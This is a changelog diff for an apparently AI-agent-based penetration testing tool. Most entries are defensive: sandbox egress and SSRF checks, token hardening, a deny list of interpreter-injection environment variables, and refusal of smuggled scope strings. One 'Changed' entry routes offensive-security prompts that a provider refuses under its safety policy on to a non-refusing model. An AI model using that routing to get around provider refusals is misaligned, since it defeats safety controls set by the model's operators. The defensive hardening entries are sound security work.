-- 意图漂移·工具名不在注册表（差距5，与差距4 同源但独立通道）：模型坚持调用一个**不存在**的工具 = 工具幻觉/意图漂移信号。静态围栏、`guardedTool.Call`、Pre/PostToolUse hook 都感知不到它（它们只对已注册工具触发；SDK 在 `execOne` 里 `Tools.Get(name)` 失败才回 `Error: unknown tool`，此时 hook 已提前 return）。唯一能看到的通道是**事件流里的 `KindToolUse`**——SDK 对模型产生的每一个 tool_use 都发该事件，不查注册表。新增 `agent/intentdrift.go`：`knownToolNames`（本 run 已知集合 = `opts.Tools` ∪ `opts.DeferredTools` ∪ **SDK 注入内置集**——TodoWrite/TaskOutput/RecallMemory/ExecuteExtraTool/WebFetch/web_search 等不在 opts.Tools 里，不并入会被误判为"不存在工具"造成假阳性刷屏；`sdkInjectedTools` 经测试断言覆盖 `tool.DefaultTools()` 全部名字，防 SDK 升级漏判）+ 按 `RunInfo` 隔离的漂移 ledger（有界 128 条/run）。`recordIntentDrift`：`KindToolUse` 时 `name ∉ known` → 记录（工具名/参数摘要/run 键/累计次数）；**同 run 同一名 ≥3 次 = 顽固意图漂移**，升级警告信号。响应：单次审计留痕不阻断（SDK 自会回 unknown tool 错误给模型），顽固则打警告。接线 `agent/capture.go` 的 `captureRunSession`（所有 agent 的唯一入口）新增 `known` 参数，`KindToolUse` case 里检测并 emit `intent_drift` 活动；5 个调用点（captureRun/chat/mainagent/worker/delegate_child）从各自 `opts` 计算传入。全部确定性、非 LLM。新增 `agent/intentdrift_test.go`（sdkInjected 覆盖 DefaultTools/并集/unknown 判定/命中与跳过/累计与升级/跨 run 隔离/排序与上限/有界）。
-- Guard 观测端点：给差距4/5 的运行时 ledger 开查询出口——`GET /api/guard/dataflow/recent`（ASI06 跨调用数据流命中）与 `GET /api/guard/intent-drift/recent`（意图漂移命中），支持 `?limit=N`（默认 50，上限 200，非法 400）。数据在 agent 进程内按 run 隔离、只读查询、走默认 JWT 鉴权（审计接口不裸奔），进程重启即清空（内存观测通道，非持久化）。新增 `server/guard_api.go`（两个 handler + `guardLimitParam`）与 `server/guard_api_test.go`（空 ledger 结构/默认 limit/上限截断/非法 limit）。
-
-### 修复
-
-- 前端 lint 门禁：升级 `@biomejs/biome` 至 2.5.15（`~2.5.15` 锁定 2.5 minor），修复 2.5.1 在 Windows 上 `lint` 子命令全局栈溢出（`workspace_worker_N has overflowed its stack`，exit 127）导致 lint/CI 门禁形同虚设的问题；同步 biome schema 版本，排除 `.next.prev-*`/`stage-test` 等本地构建备份目录，`useSortedClasses` 降为 warn。门禁恢复正常执行，`tsc --noEmit` 仍为 0。
-
-## [0.3.34] - 2026-11-28
-
-### 新增
-
-- 证据驱动分级闭环：Agent 的 `list_findings` 只读工具现返回 `triage_tier`/`harm_primitive`/`asset_tier` 三字段——`db.Node` 增加对应字段，`PopulateFindingTrafficIDs` 在同一条查询中带回分级（零额外查询），`compactFinding` 输出给模型，Agent 能回看自己产出的分级。前端 findings 主列表新增分级徽章（带紧急度色调），标签映射抽到 `lib/finding-triage.ts` 与复核队列卡共用，避免两处文案漂移。新增 `TestPopulateFindingTrafficIDsEnrichesTriage` 单测。
-
-## [0.3.33] - 2026-11-28
-
-### 新增
-
-- 证据驱动分类/分级（借 Today Security 方法论）：新增 `db/evidence_triage.go` 纯函数核心——危害原语分类（HarmPrimitive）、投机/未证实措辞检测（SpeculativeMarkers/IsSpeculative）、多 CVE 综述抗串烧检测（IsMultiCVESummary）、资产分层（AssetTier/MaxAssetTier）、五档处置分级（TriageTier，含防抖语义）、SSVC 式头条排序（HeadlineRank）、重力衰减（GravityDecay）。`findings` 表新增 `harm_primitive`/`asset_tier`/`triage_tier` 三列（插入时由纯函数计算，best-effort 不阻断入库）；`report_finding` 加准入守卫（投机措辞降级 severity 至 medium、多 CVE 综述拒绝）；复核队列卡按 `triage_tier` 稳定排序 + 危害原语/分级徽章 + 「最该处理」头条行；顺带修复历史遗留的 `AddFinding`/`AddFindingGrade` 测试签名不一致（9 参→13 参）。
-- 注册 Scrapling（D4Vinci/Scrapling, BSD-3）官方 MCP 服务器为第 13 个 MCP 数据源：`scrapling`（stdio, `cmd /c uvx scrapling@latest mcp`），默认禁用、按需启用。用于自适应网页采集、Stealth 反爬绕过与网页转 Markdown，支撑证据链 `remote_verified` 远端取证与 RAG 语料采集。种子写入 `db.go seedPojunMCPServers`，与前端 MOCK 镜像 `web/src/lib/mock/data.ts`（id 2377）同步。
-
-### 修复
-
-- 修复 triage 三列引入的 `findingSelectCols` 与手写 Scan 列数/顺序错位（详情/复核/导出接口 500）；`traffic_count` 统一置于 SELECT 末列并同步三处 Scan；补齐 17 处测试签名。
-- Windows 目录句柄 `Sync()` 报 `Access is denied` 导致流量证据落盘失败——Windows 下跳过目录 fsync（NTFS 自身保证目录项落盘），Unix 保留；修正 DeepenFinding 测试对并发配置的隐含假设。
-
-## [0.3.32] - 2026-11-26
-
-### 新增
-
-- 开源增强与智能体攻击面防御：新增 red-team-ops 阶段化（ATT&CK）工具索引技能；接入 agentic-attack-detections（MIT）与 Anthropic-Cybersecurity-Skills（Apache-2.0，818 子技能）双检测规则/技能库；补齐批量汇总报告、资产测绘、红队横向三个增强 Agent 角色。
-- Skill 供应链安全：skill 溯源 tree-hash 校验（防投毒）、skill 内容预检堵住 `skill.LoadDir` 零校验攻击面、Guard deny 规则覆盖 skill 正文注入、关闭 SC1/SC4 供应链风险面、SkillSpector baseline 白名单 + CI gate。
-- MCP 安全三件套：描述变更阻断 + 人工批准闭环、安全事件持久化 + 面板（补齐可观测）、命名空间隔离（拒绝工具全名碰撞，防跨 server 遮蔽）；WebFetch/MCP 返回值加数据块围栏标记外部内容不可信。
-- Finding 证据来源分级：模型不可自证 `remote_verified`；拦截配置变更审计；反蜜罐外泄防护（env 屏蔽 + 外泄拦截规则）；DENY 熔断（StopWorker 取消意图并禁自动重试）；无人值守模式判官策略安全收敛。
-
-### 修复
-
-- `evidence_grade` 扫描列对齐（`GetFinding`/`ListFindingsForExport` 补列）；i18n 泄漏（MCP 安全卡片文案、证据分级徽标走 i18n，英文界面不再泄漏中文）；跨平台路径匹配。
-- 全面安全审查修复 7 项：IP 围栏绕过、pin 基线污染、子进程密钥泄露、规则误伤等；api-recon 依赖升级钉版，修复 4 个已知漏洞 + 114 个未钉版。
-- 技能文件树剪枝依赖目录，消除 Skills 页无界遍历；修复 scopesentry SKILL.md frontmatter 格式。
-- 加 `.gitattributes` 防止 clone 后换行转换导致技能 tree-hash 误判篡改。
-
-## [0.3.31] - 2026-11-22
-
-### 新增
-
-- 开源发布增强版（AGPL-3.0）：在 v0.3.30 上游基础上合入本地增强快照。
-- 记忆系统：`memories` 表 + 自动沉淀（含投毒过滤）+ Obsidian 同步 + 记忆库页面。
-- 子代理委派：`delegate_task` + 生命周期状态机 + 事件 broker + 共享状态 + 竞态修复。
-- 群聊：room/discussion 策略 + rooms/members/events 持久化 + groups 页面。
-- 前端：全局搜索、洞察、任务对比、渗透报告、子代理/记忆/Obsidian 视图。
-- 工具链：httpx/katana/nuclei 集成、断点恢复、渐进式披露 Skill、MCP 模板库。
-- README 增加 AGPL/Go/CI/版本/Stars/Forks/Last-commit 徽章。
-
-### 修复与安全
-
-- 认证限流、JWT `token_version` 撤销、SSRF 逐跳防护、记忆投毒确定性过滤、前端 401 语义化、请求体上限、`putSettings` 原子化、CORS 白名单、符号链接防护。
-
-## [0.3.30] - 2026-11-14
-
-### 新增与改进
-
-- 新增 MCP 服务端：外部智能体可通过 `/mcp`（Streamable HTTP）查看任务与漏洞、创建任务、暂停/恢复任务及补充提示。提供访问令牌的权限范围、企业限制、任务限额、有效期和吊销，以及调用审计、来源 IP/CIDR 白名单与可信代理配置。默认关闭；该端点使用独立访问令牌认证，不使用 HTTP Basic Auth。
-- 统一出站 HTTP 请求标识：Go 请求与两个 Python 采集模板从 20 个标准桌面浏览器 User-Agent 中随机选择，保留环境变量和显式请求头覆盖，同一请求的重定向与重试复用选定值。此变化仅涉及 HTTP 请求头。
-
-### 修复
-
-- 命令拦截除匹配原始工具输入 JSON 外，也匹配解码后的嵌套字符串值，修复换行、制表符和转义引号导致危险命令漏拦的问题；保留原始 JSON 规则及非 JSON 输入的兼容行为。
-- 升级 `go-mitmproxy` v1.9.2 → v1.9.5，修复上游 SOCKS5 握手失败时的空指针 panic；失败时返回 502，并正常触发代理失败回调。
-- 修正 README 中前端构建产物的复制命令，避免目录嵌套并创建目标目录。
-
-## [0.3.29] - 2026-11-11
-
-### 新增与改进
-
-- 新增可选「无成果止损」：按实际运行时长、独立漏洞数量与最低等级做一次检查，未达标时自动收尾并显示「无成果停止」；暂停、排队及计划窗口外不计时，复活后重新计时，默认关闭。停止状态复用 `timeout`，已有 `on_task_timeout` 触发器仍会执行并可能消耗 token。
-- 任务详情新增只读文件浏览，支持目录导航、最近文件、文本与图片预览、单文件下载及目录 ZIP 下载；展示意图目录对应的标题和状态，并提供中英文界面。
-
-### 修复
-
-- 无成果检查与漏洞写入串行化，并在同一事务内重新计算独立漏洞数量，避免临界时刻已达到成果要求的任务被误停止。
-- 旁路问答摘要为空、被截断或过长时自动重试一次，并细分失败原因；失败摘要不写入缓存，重试计入原有调用次数、用量及超时限制。
-
-## [0.3.28] - 2026-11-10
-
-### 新增与改进
-
-- 新增英文界面和语言切换，覆盖任务、审批、设置、通知及计划任务等页面，并统一常用状态、日期与错误提示的翻译。
-- 流量页面展示完整流量 ID，支持按 ID 搜索及在 HTTP 环境复制；Agent 可直接使用该 ID 读取已有流量。
-- 漏洞统计与列表使用相同筛选条件，区分独立漏洞和原始上报记录数量。
-
-### 修复
-
-- Basic Auth 会话失效时在当前标签页恢复认证，避免后台请求反复弹出浏览器认证框，并保留应用登录状态。
-- 修复英文界面预览、覆盖度图谱生命周期及部分页面运行时错误，并为认证、出站探测等错误补充可翻译的错误码。
-
-## [0.3.27] - 2026-11-05
-
-### 新增与改进
-
-- 任务全局资产共享改为可选启用，默认不跨任务共享资产。
-
-### 修复
-
-- 自定义出站 IP 探测服务配置持久化，重启后不再丢失。
-
-## [0.3.26] - 2026-11-03
-
-### 新增与改进
-
-- 接入 Jev 拦截判定模型并对齐官方 System One 协议，含多轮评审修正。
-- 代理异常自动暂停与重连恢复，暂停/恢复屏障在锁内安装，防止复活已耗尽任务。
-- 漏洞报告撰写对话可复用，报告截图支持归档与弹窗调整。
-- 任务列表新增列显示设置；审批记录展示 Agent 来源。
-- 出站检索改用 DeepSeek Search API。
-
-### 修复
-
-- 健康检查要求 Basic Auth，移除公开响应中的应用指纹。
-- 导出保留 UTF-8 文件名；修复截图拖拽重影与报告对话滚动位置。
-
-## [0.3.25] - 2026-10-30
-
-### 新增与改进
-
-- 任务网络拓扑重构：按分区布局节点、支持拓扑模式切换与视口重置，节点坐标与 G6 样式绑定。
-- 统一 HTTP 数据包编辑器，Repeater 请求重放工作区重新设计；数据包摘要展示抓取时间。
-- 新增容器资源监控，资源状态在仪表盘展示并支持非 Linux 构建。
-- 任务流量历史与报告恢复；漏洞报告与证据导出改进。
-- 漏洞新增日期范围筛选、结构化复现截图与旁路问答面板。
-
-### 修复
-
-- 出站探测安全加固；修复漏洞时间排序、分页大小与拓扑坐标/映射进度状态等问题。
-
-## [0.3.24] - 2026-10-26
-
-### 新增与改进
-
-- 发现页新增 Burp 风格 Repeater 侧边栏工作区，支持完整 HTTP 请求编辑、抓取流量导入、重发草稿批量管理与 HTTP LAN 环境使用。
-- 新增多模型 Worker 池，可按 LLM 配置分配并发会话；任务与模板支持备注展示和 Worker 运行数量配置。
-- 漏洞列表支持分组去重建议与候选排序，减少重复确认噪音。
-- 任务发现页支持严重度筛选与排序。
-- Go 升级至 1.26.10，应对 eMudhra 中间 CA 被撤销信任。
-
-### 修复
-
-- 多轮评审修复 Repeater 发送竞态、二进制正文预填、一次性传输超时与连接回收、数字主机 SSRF、Cookie 合并及弹窗布局等问题。
-
-## [0.3.23] - 2026-10-20
-
-### 新增与改进
-
-- 新增可选任务情报自动记录与查看：会话跳转来源、内容直接展示、分类颜色区分。
-- 新增可选凭据处理，带依赖开关与流量证据展示；凭据流量卡片支持 HTTP 环境复制。
-
-### 修复
-
-- 拦截判定失败默认重试三次，模型调用失败默认转人工审批。
-- 计划窗口外的手动任务启动不再被跳过；修复情报内容搜索与返回导航。
-
-## [0.3.22] - 2026-10-19
-
-### 新增与改进
-
-- 任务与计划任务支持内联备注，列表编辑器与名称悬停操作对齐。
-- 在线更新支持可选代理；Demo 站点部署至 Vercel 并按项目 API 配置生产域名。
-
-### 修复
-
-- 启动后才打开的日历窗口不再被跳过；Windows 下技能 API 路径规范化。
-- 计划任务 ID 与任务列表对齐。
-
-## [0.3.21] - 2026-10-15
-
-### 修复
-
-- LLM HTTP 请求实施严格速率限制，审批模型调用重试次数可配置。
-- 漏洞分组后保留任务严重度计数；复制 HTTP 数据包保留空行。
-- 审批提示词编辑器填充卡片高度。
-
-## [0.3.20] - 2026-10-13
-
-### 修复
-
-- 改进静态脚本审查，默认交由模型判定。
-
-## [0.3.19] - 2026-10-12
-
-### 新增与改进
-
-- 审批脚本审查不完整时的处理路径可配置。
-
-### 修复
-
-- 避免脚本快照误判为需审查；修复审批详情空白区域。
-
-## [0.3.18] - 2026-10-12
-
-### 审批审查
-
-- 新增脚本审查快照，向审查模型提供直接引用脚本的路径、大小、SHA-256 和源码；快照不完整时强制转人工审批。
-- 新增审批旁路问答会话，支持基于审批上下文连续追问，且旁路模型不能执行工具或改变审批状态。
-- 新增审批记录全文检索、审批编号精确定位、日期范围筛选及状态、判定来源组合筛选。
-- 修复审批详情脚本区域裁切、脚本展开状态显示和旁路面板关闭后的聊天布局问题。
-
-## [0.3.17] - 2026-10-10
-
-### 计划任务
-
-- 新增日历式计划任务，支持按时间规则创建、编辑、启停和删除任务。
-- 任务列表支持查看计划状态与下一次运行时间，并补充计划任务管理页面。
-- 支持按日期范围筛选计划任务、日历式运行时间线和批量选择操作。
-- 优化立即运行、暂停来源与状态颜色展示，并在计划状态变化后刷新时间线。
-
-## [0.3.16] - 2026-10-09
-
-### 访问控制
-
-- 新增可选的 HTTP Basic Auth 访问控制，可在系统设置中配置，并修复配置持久化占用请求锁的问题。
-
-### 同一漏洞的重复上报归并
-
-- Reporter 在生成独立报告后按同任务候选证据判断同一实际缺陷，明确重复时归并，证据不足时提交人工确认建议。
-- 新增可展开漏洞文件夹、统一报告、原始等级分布、独立漏洞/上报记录统计及归并历史；每条原报告、证据和流量继续保留。
-- 支持手动整理所选历史记录、移出成员与防止自动再次归并，继承任务保持只读。
-- 统一报告采用证据版本校验；导出默认统一报告，可包含原始子报告，未生成或过期时明确提示并保留原材料。
+- **Step slices are no longer read as bracketed IPv6 addresses.** A subscript glued to an identifier, like the Python slice `d[::2]` or the Ruby `a[1::2]`, was extracted as the address `::2`: its bounds happen to parse as a valid IPv6, and the gate then prompted for a connection the command never makes. `[...]` glued to an identifier, to the `]` closing a chained subscript or to the `)` of a call result is read as subscript syntax and consumed as no target; the URL form `http://[::2]:8080/` keeps reading as an address.
+- **Company egress is promoted only from operator-approved company scope.** A sandboxed worker could register assets with `insert_assets` (an attacker IP or domain attributed to the company through its domain or ICP rule), and the agent could add rules with `add_company_scope`; the next operator selection or re-approval of the company copied those hosts into `task_scope_egress`, persistently widening the approved sandbox egress. The approval snapshot now copies only `company_scope` domain and IP/CIDR rules with the new `approved_by_operator` flag (migration `0025_company_scope_approved.sql`), which only the operator company API sets; `add_company_scope` and the ScopeSentry sync store rules with the flag off. Existing rules are backfilled as approved. Behaviour change: a domain or IP discovered only in assets is no longer reachable from the sandbox until it is added explicitly to the company scope (operator) or to the task scope. Egress rows already frozen by earlier approvals are not purged by this change, and re-approving the company does not remove them (the snapshot only adds rows); removing the company from the task scope drops its rows, and approving it again rebuilds them from approved rules only.
+- **Session tokens accept only HS256 and carry an issuer and audience.** Token checks accepted any HMAC algorithm (HS384, HS512) signed with the session key; they now accept only HS256. New tokens have `iss: artex` and `aud: artex-api`, and a token that has either claim with another value is rejected. Tokens issued by earlier releases have neither claim and stay valid until they expire, so upgrading does not sign anyone out.
+- **`WebFetch` redirects through a proxy are checked against the sandbox egress policy.** In `ARTEX_SANDBOX=required` mode only the first URL of a `WebFetch` call was checked against the task's egress policy. With an operator or recording proxy configured, the sandbox dialer only connects to the proxy, so a redirect from an allowed URL to a cloud metadata address (169.254.169.254), a loopback or private address, or a domain outside the task scope was followed. Every redirect hop is now checked against the same egress policy before it is followed, and a hop the policy does not allow fails the call.
+- **Sandbox egress URL checks fail closed on DNS and check every resolved address.** In `ARTEX_SANDBOX=required` mode, `EgressPolicy.CheckURL` (the check WebFetch, the shared browser and the custom HTTP tool run on a target URL) allowed an in-scope name whose lookup failed or returned no addresses, and allowed a name that resolved to several addresses as soon as the first allowed one was found, even when the others were private, loopback, IPv6 or the cloud metadata address. Through an explicit proxy or the shared browser, which resolve the target themselves, this is the only check on the target. A lookup error or an empty answer is now a denial, and every resolved address (A and AAAA, all answers) must be allowed. Sandboxed custom HTTP tool transports now disable keep-alives on every transport, including an operator proxy and the recording proxy, so each request opens a new connection that the sandbox dialer checks again (#794). Behaviour change: an in-scope name the panel cannot resolve is refused, even when the proxy or the browser could resolve it, and a name that answers a private, loopback, link-local or IPv6 address next to a public one is refused unless that address is in the scope CIDRs.
+- **An interrupted task deletion no longer shares its staging directory with the executor group.** Since #822 a task deletion stages the task files in an owner-only `.delete-staging-<id>-*` directory next to each source (`data/tasks`, `data/spill/tasks`, `data/transcripts`). A staging directory left by a crash, or kept on purpose by a failed rollback or purge, was treated as a task directory at the next start with the executor drop enabled: the start made it world-readable and shared the staged workspace with the executor group. The start now shares only directories named by a task ID, and settles leftover staging before any task runs: the staging of a deleted task is removed, the staged files of a live task move back when their original path is free, and an entry whose path exists again stays staged, unshared, and is logged.
+
+### Added
+
+- **Kubernetes sandbox backend for `artex-runner`.** With `ARTEX_RUNNER_BACKEND=kubernetes` each task runs in a worker pod behind its own egress-proxy pod, created through the Kubernetes API with no container runtime socket. The worker runs as uid/gid 10001 with `runAsNonRoot`, a read-only root filesystem, all capabilities dropped, `seccomp: RuntimeDefault`, no service-account token and no service links, and mounts only its task directory. Per-task NetworkPolicies are created before the pods and deleted after them: the worker can reach only its own proxy, and the proxy only cluster DNS, public addresses and the task's scope CIDRs. No scope opens the cluster's own ranges, the API server or cloud metadata: set `ARTEX_KUBE_CLUSTER_CIDRS` to the pod, service and node CIDRs, plus the API server endpoint addresses when they lie outside them as on managed clusters (without it, private scope CIDRs are dropped). The runner waits until the policies are in effect before the first command, runs commands through `pods/exec`, and re-adopts task pods after a restart.
+- **User, identity and session tables (#790).** Migration `0029_users.sql` adds `users` (case-insensitive unique username, optional email and password hash, account source, break-glass flag, disabled time), `user_identities` (an identity-provider subject linked to one user; never matched by email) and `user_sessions` (one row per token id, with expiry and revocation), plus their store functions in `db/users.go`. The existing `ARTEX` account is seeded as the break-glass local user; its password stays in the setting login reads. Nothing reads these tables yet: login and sessions are unchanged.
+
+- **Slack notification channel**: System → Notifications can push findings to Slack by pasting an Incoming Webhook URL; each URL posts to the channel, or the installer's own direct messages, chosen when it was created in Slack. Only `https://hooks.slack.com/services/…` (and the GovSlack host) is accepted, and the URL is stored sealed and masked like other channel credentials. Finding text is escaped (`&`, `<`, `>`) so it cannot mention `@channel` or hide a link, digests are packed under 3,900 characters and link unfurling is off. The form explains the Slack setup steps in every console language.
+
+- **The task target gate has a UI.** `target_gate` was API-only (`POST /api/tasks`, `PATCH /api/tasks/{id}`), so an operator could neither see nor change it: a task-level block rule added to a task whose gate was off never reached a network target, because `CheckTargets` returns before any rule is matched. The create-task sheet now carries a `Network target gate` selector (auto / on / off; auto leaves the backend default of on for scoped tasks) and warns when block rules would be stored unenforced, and the task overview's task-level rule card carries a switch with the live state, an explicit warning while enabled block rules exist with the gate off, and a retry when the state cannot be read. The switch writes through `PATCH /api/tasks/{id}` and takes effect on the next tool call. The gate governs the targets a tool call declares, not a sandboxed worker's sockets (the sandbox egress list decides those), turning it on also attaches the panel-hosted shared browser in sandbox mode, an unpinned target waits out the 300 s bound before the call is refused, task allow rules do not affect the gate, and each flip is recorded in the task's activity history with the operator, the client address, and the previous and new setting; the chat side's `target_gate` still has no UI.
+
+- **Proxy pool storage and API (#545, part 1 of 4).** A `proxy_pool` table (migration `0028_proxy_pool.sql`) and an operator API, `GET/POST /api/proxy-pool` and `PATCH/DELETE /api/proxy-pool/{id}`, store labelled candidates for the global proxy. Nothing activates an entry yet: the global proxy and every route that follows it are unchanged. Addresses (`http`, `https` or `socks5`, optional `user:pass`) are normalized (lower-case scheme and host, explicit default port, no path or query), sealed at rest (AAD `proxy_pool.address`) and never returned: reads give `__masked__` and `address_set`, and a masked address on update keeps the stored one. Uniqueness is on an HMAC of the normalized address under a sub-key of the secret key, recomputed by key rotation, since sealing is randomized. The schema allows at most one active entry and only an enabled one, and the API refuses to disable or delete the active entry (409). `egress_ip`, `last_check_at` and `last_check_ok` are left for the health check and are null until one runs.
+
+- **Log rotation for the long-running containers.** `docker-compose.yml` and `docker-compose.ghcr.yml` now cap the logs of `postgres`, `artex` and `artex-runner` at three files of 10 MB each (`json-file` driver), through a shared `x-logging` anchor. Before, Docker kept their logs without limit, so a chatty task could fill the disk; on Docker Desktop a full VM disk turns the whole VM read-only. Operators who use another logging driver can drop the `logging` lines.
+
+- **Pinned DNS servers for task containers.** `ARTEX_TASK_DNS` sets the resolver of the task's egress proxy, the only container that resolves target names. Comma- or space-separated IPs; invalid entries are dropped with a warning; unset keeps Docker's embedded resolver.
+
+- **`domain_suffix` asset interception rule kind**: a domain and its subdomains, matched on a label boundary. `example.com` matches `example.com` and `a.example.com`, but not `a.example.com.other.net` or `badexample.com`, which `fuzzy_domain`'s substring match also lets through; that makes it the kind to use for a task allow-list that covers a site. `*.example.com` and `.example.com` are stored as `example.com`. It is the label-boundary semantics the sandbox egress policy already applies, and a `domain_suffix` allow rule is now a scope domain for that policy too (`taskSandboxRunInfo` already read the kind). `fuzzy_domain` is unchanged. Migration `0026_asset_intercept_domain_suffix.sql` widens the `kind` CHECK constraint of both rule tables.
+
+- **egress-guard scope lists can be derived from the approved task scope** (#421): `egress-guard/export-scope.sh` regenerates `lists/scope-domains.txt` and `lists/scope-cidrs.txt` from PostgreSQL through the new `artex -export-egress-guard-scope`. It reuses the derivation of the per-task sandbox egress proxy, so only operator-approved task scope, frozen company grants and operator task allow rules are exported, never agent-added, auto-added or expanded rows. Each list is replaced by rename, and only after the complete export was read and checked; an export that fails or is malformed changes neither list, and an empty export is refused unless `--allow-empty` is given. The overlay stays opt-in and still reads the lists at startup, so the guard is restarted to apply them.
+
+### Changed
+
+- **The LLM failover chain treats a provider content/safety refusal as a reason to try the next profile, not a dead end.** `shouldFailover` returned `false` for every HTTP 400, on the grounds that a malformed request fails identically everywhere. That holds for a malformed or over-long request, but not for a provider content/safety refusal: OpenAI returns 400 `cyber_policy` for offensive-security prompts (and Azure returns 400 `content_filter`), while a different, non-refusing model configured later in the chain may accept the same request — so the chain now fails over on a 400 whose body carries a known refusal code (`cyber_policy`, `content_policy_violation`, `invalid_prompt`, `content_filter`). Matching is on those specific codes, so request-shape 400s that merely contain the word *safety* (OpenAI's `safety_identifier`, Gemini's `safety_settings`) are not retried. Because a refusal is the model's own policy and not an outage, it is excluded from the profile's failover-health score: repeated refusals of one prompt no longer trip a healthy profile's circuit breaker.
+
+- **A wrong current password on `POST /api/auth/change-password` answers 403 instead of 401.** A 401 on that route now means the session is missing or expired, and the client clears the session and returns to the login page. A wrong current password is a failed re-check on a valid session, so it answers 403 with the existing message and the change-password dialog keeps the operator signed in. `/api/auth/login` still answers 401 for bad credentials.
+
+### Fixed
+
+- **Agents are shown the container work directory in sandbox mode.** In `ARTEX_SANDBOX=required` mode the prompt named the panel host path under `/app/data/tasks`, so a script that used an absolute path wrote to the read-only `/app` and lost its captured responses. The prompt now names the worker path (`/workspace/...`) and tells the agent to use relative paths for shell and file tools.
+- **Finding retests get an independent sandbox in required mode** (related to #805): the first retest turn uses its own worker and workspace, shared by Bash and file tools, and inherits only the source task's operator-approved egress scope. Completion, failure and cancellation remove the worker, proxy and network while retaining evidence files. Shutdown waits for conversation cleanup. Standalone chats and follow-up discussion of sealed retests still have no execution context.
+- **The goal decomposer caches its system prompt**: `DecomposeGoalsWithProvider` built its session without a `DynamicBoundary`, and Norma reads 0 as "no cache breakpoint", so each turn of goal decomposition resent its tools and system prompt uncached on Anthropic profiles. It now sets 1, the same breakpoint #836 gave the other agents without global MCP tools.
+- **Exec requests can no longer set the worker's proxy, `PATH` or interpreter start-up variables, or smuggle scope entries.** The runner accepted any non-secret env name in an exec request. It now refuses with 400 the proxy variables (any case), `PATH`, `LD_*`, and variables that make a shell or interpreter run extra code (`BASH_ENV`, `ENV`, `SHELLOPTS`, `PS4`, `NODE_OPTIONS`, `PERL5OPT`, `PYTHONSTARTUP` and similar); the panel drops them from the env it forwards. Scope entries are checked one by one and passed on in canonical form: an entry that is not a valid domain, prefix or address, or an IPv6 address with a zone, is dropped and logged with the task, never split at a comma, so `1.2.3.4/32,10.0.0.0/8` or `fe80::1%x,0.0.0.0/0` can no longer add scope nobody approved. Scope lists are capped at 8,192 entries and 120 KiB each.
+- **Docker updates reuse the runtime image layers again**: the runtime stage declared `ARTEX_VERSION` and `ARTEX_REVISION` before its first `RUN`, and a declared build argument is part of the cache key of every later `RUN`. `update.sh` writes the new commit into `.env`, so each update reinstalled apt packages, bbot, Playwright and the rest of the stage (6 to 11 minutes per update) and left another copy of about 8 GB of layers in the build cache. The arguments and the `LABEL` that uses them now come at the end of the stage. The Go, Next.js and npm caches are also kept between builds as BuildKit cache mounts, so a code change recompiles only what changed: an update rebuild drops to well under a minute.
+- **A command that exits 124 no longer removes the Docker worker.** The runner treated every exit code 124 as its own timeout and removed the task's worker container, which also stopped the task's background jobs. Commands such as `timeout 5 curl ...` exit 124 by themselves. An exit 124 now counts as a runner timeout only when the command ran for at least `timeout_ms`.
+- **An `exact_ip` task allow rule grants sandbox egress**: the egress allowlist read task allow rules of kind `ip`, which the rule tables never store, so an `exact_ip` allow rule granted nothing. A task scoped to one private address (`10.0.0.5`) could not reach it from the sandbox, directly or through a name resolving only to it. `exact_ip` allow rules now join the allowed CIDRs as a host prefix, like `cidr` allow rules.
+- **Malformed domain patterns are refused on asset interception rules.** `exact_domain` and `domain_suffix` patterns (global rules, task rules, task creation and task templates) are now answered 400 when they contain whitespace or a control character, an empty label (`a..example.com`, a leading dot, or more than one trailing dot: `example.com..` used to be stored as `example.com.`, a form raw consumers do not match), a single label (`com`, refused for `domain_suffix` too, so a TLD-wide rule is out of scope), a URL or wildcard character (`*`, `/`, `:`; `exact_domain` took `https://example.com` or `*.example.com` and never matched), an IP literal or an all-digit last label (`192.0.2.1`, `127.1`; use `exact_ip` or `cidr`), or a non-ASCII or `xn--` label the IDNA profile refuses (`_bücher.example`), which has no single canonical spelling. `fuzzy_domain` patterns refuse whitespace, control characters and a doubled dot (including the ideographic and fullwidth dots after canonicalisation), and keep leading and trailing dots and single labels (`.gov.cn`). Valid domains are stored exactly as before, and the matcher still canonicalizes targets leniently. Existing rows are not migrated. The intercept layer now uses `idna.Lookup` for target names, the profile the rules use; the previous profile had the same options, so target normalisation does not change, and its comment wrongly said it accepted underscore labels: both profiles refuse them, and such a name is compared lower-cased as written.
+- **Switching a task's target gate off releases its waiting approvals**: the waiter observes the live flag on its 2 s poll, closes open requests so a late click can no longer pin the target, and lets a plain target-gated call continue as it would on an ungated task; a call whose rule or judge approval was merged into the request is told to retry, since that approval was not given. An approval clicked after the switch (before the close, or on another instance) is refused under the task row lock and recorded as a system denial without approver; the decide API answers 409 (#804).
+- **`GET /api/tasks/{id}/scope` reports scope approval**: the query behind it did not select `approved_by_operator` or `expanded`, so every row came back with `approved_by_operator: false` and `expanded: false`, including operator-approved rows that grant sandbox egress. The rows now carry both columns as stored, for the task's own scope and for its source tasks' scope.
+- **The OpenAI Responses format no longer defaults to `gpt-5`**: OpenAI shuts `gpt-5` down on 2026-12-11 and lists `gpt-6.2-sol` as its replacement, so `ARTEX_LLM_PROVIDER=openai-responses` without `ARTEX_LLM_MODEL` (or a profile saved through the API without a model) would start failing then. The default is now `gpt-6.2-sol`; a model set in the profile or in `ARTEX_LLM_MODEL` is kept as is. A gateway set with `ARTEX_LLM_BASE_URL` that does not serve `gpt-6.2-sol` needs `ARTEX_LLM_MODEL` set explicitly.
+- **`start.sh` stops during a crash backoff**: a SIGTERM or SIGINT that arrived while the supervisor slept before a restart was handled only after the sleep, and the loop then started `artex` again and waited on it, so `docker stop` waited out its grace period and SIGKILLed a freshly started server. The backoff sleep can now be interrupted, and the loop checks for a pending stop before each launch. `scripts/test-start-sh.sh` covers it in CI.
+- **A paused task no longer times out**: the deadline coordinator kept counting while a task was paused, so a task paused past its deadline (or restored paused after a restart) ran a final planner round and was set to `timeout` before it could be resumed, and after a resume the engine still used the deadline cached before the pause. The coordinator now waits while the task is paused, and resuming refreshes the cached deadline with the paused interval credited back (#1).
+- **The empty sandbox egress warning is written once per task start.** In `ARTEX_SANDBOX=required` mode, the warning added in #833 for a task whose scope rows grant no egress was appended again, as an activity and a log line, on every `Engine.Run` call. The engine calls `Run` again on a task that is already running (resume, intent rerun, finding follow-up, goal decomposition, the active-task endpoint), so the activity feed filled up with copies. The check now runs only when the task really starts.
